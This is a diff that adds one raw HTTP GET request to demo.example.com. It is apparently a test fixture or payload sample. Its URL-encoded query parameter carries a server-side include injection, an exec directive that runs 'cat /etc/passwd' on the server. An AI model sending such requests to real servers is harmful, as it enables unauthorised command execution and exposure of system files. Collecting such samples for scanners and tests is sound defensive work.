@@ -1,0 +1,4 @@
+GET /a?s=%3C%21--%23exec%2Bcmd%3D%22cat%2B%2Fetc%2Fpasswd%22--%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
